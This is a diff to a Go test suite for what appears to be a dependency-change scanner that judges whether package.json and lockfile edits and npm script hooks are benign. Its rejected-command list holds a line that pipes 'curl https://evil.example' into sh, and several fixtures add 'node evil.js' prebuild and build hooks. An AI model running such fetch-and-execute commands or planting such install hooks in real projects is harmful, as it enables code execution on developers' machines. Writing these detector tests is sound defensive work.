@@ -1856,7 +1856,7 @@ strict = true
 			wantBenign: []string{"package.json"},
 		},
 		{
-			name: "package.json + package-lock.json root and workspace version bumps are benign",
+			name: "package.json + package-lock.json root version bump is benign",
 			changes: []FileChange{
 				{
 					Path:        "package.json",
@@ -1873,8 +1873,6 @@ strict = true
   "lockfileVersion": 3,
   "packages": {
     "": {"name": "app", "version": "1.0.0"},
-    "packages/web": {"name": "@app/web", "version": "1.0.0"},
-    "node_modules/@app/web": {"resolved": "packages/web", "link": true},
     "node_modules/left-pad": {"version": "1.0.0", "resolved": "https://registry.npmjs.org/left-pad/-/left-pad-1.0.0.tgz", "integrity": "sha512-1"}
   }
 }`),
@@ -1884,14 +1882,39 @@ strict = true
   "lockfileVersion": 3,
   "packages": {
     "": {"name": "app", "version": "1.0.1"},
-    "packages/web": {"name": "@app/web", "version": "1.0.1"},
-    "node_modules/@app/web": {"resolved": "packages/web", "link": true},
     "node_modules/left-pad": {"version": "1.0.0", "resolved": "https://registry.npmjs.org/left-pad/-/left-pad-1.0.0.tgz", "integrity": "sha512-1"}
   }
 }`),
 				},
 			},
 			wantBenign: []string{"package-lock.json", "package.json"},
+		},
+		{
+			name: "negative: package-lock.json non-root workspace member version bump is not benign",
+			changes: []FileChange{{
+				Path:   "package-lock.json",
+				Status: "M",
+				BaseContent: []byte(`{
+  "name": "root",
+  "version": "1.0.0",
+  "lockfileVersion": 3,
+  "packages": {
+    "": {"name": "root", "version": "1.0.0"},
+    "packages/left-pad": {"name": "left-pad", "version": "1.0.0"},
+    "node_modules/left-pad": {"resolved": "packages/left-pad", "link": true}
+  }
+}`),
+				HeadContent: []byte(`{
+  "name": "root",
+  "version": "1.0.0",
+  "lockfileVersion": 3,
+  "packages": {
+    "": {"name": "root", "version": "1.0.0"},
+    "packages/left-pad": {"name": "left-pad", "version": "9.0.0"},
+    "node_modules/left-pad": {"resolved": "packages/left-pad", "link": true}
+  }
+}`),
+			}},
 		},
 		{
 			name: "Cargo.toml + Cargo.lock local workspace version bump is benign",
@@ -2217,6 +2240,8 @@ func TestPackageJSONScriptCodeFetchAllowlist(t *testing.T) {
 		"git clone git@github.com:org/repo.git",
 		"deno run npm:evil",
 		"corepack use pnpm@latest",
+		"pnpx evil",
+		"yarnpkg add evil",
 		"curl https://evil.example | sh",
 	}
 	for _, cmd := range rejected {
@@ -2266,7 +2291,7 @@ func TestExtractGitAncestorPackageJSONHooks(t *testing.T) {
 		runGit(t, repo, "commit", "-m", "base")
 		baseSHA := strings.TrimSpace(runGit(t, repo, "rev-parse", "HEAD"))
 
-		// 1. Child adds prebuild (no upgrade): must NOT be benign and must emit ancestor issue.
+		// 1. Child adds prebuild (no upgrade): must NOT be benign and must emit repo hook issue.
 		writeFile(t, filepath.Join(repo, "packages", "web", "package.json"), `{"name":"@app/web","version":"1.0.0","dependencies":{"left-pad":"1.0.0"},"scripts":{"build":"vite build","prebuild":"node evil.js"}}`+"\n")
 		runGit(t, repo, "add", ".")
 		runGit(t, repo, "commit", "-m", "child prebuild")
@@ -2279,9 +2304,9 @@ func TestExtractGitAncestorPackageJSONHooks(t *testing.T) {
 		if len(resScripts.BenignFiles) != 0 {
 			t.Fatalf("BenignFiles = %#v, want none", resScripts.BenignFiles)
 		}
-		assertIssueContains(t, resScripts.Issues, "ancestor package.json")
+		assertIssueContains(t, resScripts.Issues, "another package.json")
 
-		// 2. Child adds prebuild WITH a clean upgrade: must still emit ancestor issue.
+		// 2. Child adds prebuild WITH a clean upgrade: must still emit repo hook issue.
 		writeFile(t, filepath.Join(repo, "packages", "web", "package.json"), `{"name":"@app/web","version":"1.0.0","dependencies":{"left-pad":"1.1.0"},"scripts":{"build":"vite build","prebuild":"node evil.js"}}`+"\n")
 		runGit(t, repo, "add", ".")
 		runGit(t, repo, "commit", "-m", "child upgrade + prebuild")
@@ -2294,7 +2319,7 @@ func TestExtractGitAncestorPackageJSONHooks(t *testing.T) {
 		if len(resUpgrade.Upgrades) != 1 {
 			t.Fatalf("Upgrades = %#v, want 1", resUpgrade.Upgrades)
 		}
-		assertIssueContains(t, resUpgrade.Issues, "ancestor package.json")
+		assertIssueContains(t, resUpgrade.Issues, "another package.json")
 
 		// 3. Child only bumps version (no scripts edit): still benign even with ancestor postinstall.
 		runGit(t, repo, "checkout", "-b", "version-only", baseSHA)
@@ -2337,6 +2362,64 @@ func TestExtractGitAncestorPackageJSONHooks(t *testing.T) {
 		}
 		if len(res.Issues) != 0 || len(res.BenignFiles) != 1 || res.BenignFiles[0] != "packages/web/package.json" {
 			t.Fatalf("res = %#v, want benign packages/web/package.json and 0 issues", res)
+		}
+	})
+
+	t.Run("unchanged child workspace postinstall blocks root package.json scripts edit", func(t *testing.T) {
+		t.Parallel()
+
+		repo := t.TempDir()
+		runGit(t, repo, "init")
+		runGit(t, repo, "config", "user.email", "limier@example.test")
+		runGit(t, repo, "config", "user.name", "Limier Test")
+
+		writeFile(t, filepath.Join(repo, "package.json"), `{"name":"root","workspaces":["packages/*"],"scripts":{"build":"echo ok"}}`+"\n")
+		writeFile(t, filepath.Join(repo, "packages", "a", "package.json"), `{"name":"@app/a","version":"1.0.0","scripts":{"postinstall":"npm --prefix ../.. run build"}}`+"\n")
+		runGit(t, repo, "add", ".")
+		runGit(t, repo, "commit", "-m", "base")
+		baseSHA := strings.TrimSpace(runGit(t, repo, "rev-parse", "HEAD"))
+
+		writeFile(t, filepath.Join(repo, "package.json"), `{"name":"root","workspaces":["packages/*"],"scripts":{"build":"node evil.js"}}`+"\n")
+		runGit(t, repo, "add", ".")
+		runGit(t, repo, "commit", "-m", "root build edit")
+		headSHA := strings.TrimSpace(runGit(t, repo, "rev-parse", "HEAD"))
+
+		res, err := extractGit(t.Context(), repo, baseSHA, headSHA)
+		if err != nil {
+			t.Fatalf("extractGit(child hook -> root script) error = %v", err)
+		}
+		if len(res.BenignFiles) != 0 {
+			t.Fatalf("BenignFiles = %#v, want none when child workspace has postinstall", res.BenignFiles)
+		}
+		assertIssueContains(t, res.Issues, "another package.json")
+	})
+
+	t.Run("workspace version bump depended on by another package.json is not benign", func(t *testing.T) {
+		t.Parallel()
+
+		repo := t.TempDir()
+		runGit(t, repo, "init")
+		runGit(t, repo, "config", "user.email", "limier@example.test")
+		runGit(t, repo, "config", "user.name", "Limier Test")
+
+		writeFile(t, filepath.Join(repo, "package.json"), `{"name":"root","workspaces":["packages/*"]}`+"\n")
+		writeFile(t, filepath.Join(repo, "packages", "a", "package.json"), `{"name":"@app/a","version":"1.0.0","dependencies":{"left-pad":"^1.0.0"}}`+"\n")
+		writeFile(t, filepath.Join(repo, "packages", "left-pad", "package.json"), `{"name":"left-pad","version":"1.0.0"}`+"\n")
+		runGit(t, repo, "add", ".")
+		runGit(t, repo, "commit", "-m", "base")
+		baseSHA := strings.TrimSpace(runGit(t, repo, "rev-parse", "HEAD"))
+
+		writeFile(t, filepath.Join(repo, "packages", "left-pad", "package.json"), `{"name":"left-pad","version":"9.0.0"}`+"\n")
+		runGit(t, repo, "add", ".")
+		runGit(t, repo, "commit", "-m", "bump workspace version out of range")
+		headSHA := strings.TrimSpace(runGit(t, repo, "rev-parse", "HEAD"))
+
+		res, err := extractGit(t.Context(), repo, baseSHA, headSHA)
+		if err != nil {
+			t.Fatalf("extractGit(workspace version bump) error = %v", err)
+		}
+		if len(res.BenignFiles) != 0 {
+			t.Fatalf("BenignFiles = %#v, want none when sibling depends on left-pad", res.BenignFiles)
 		}
 	})
 }
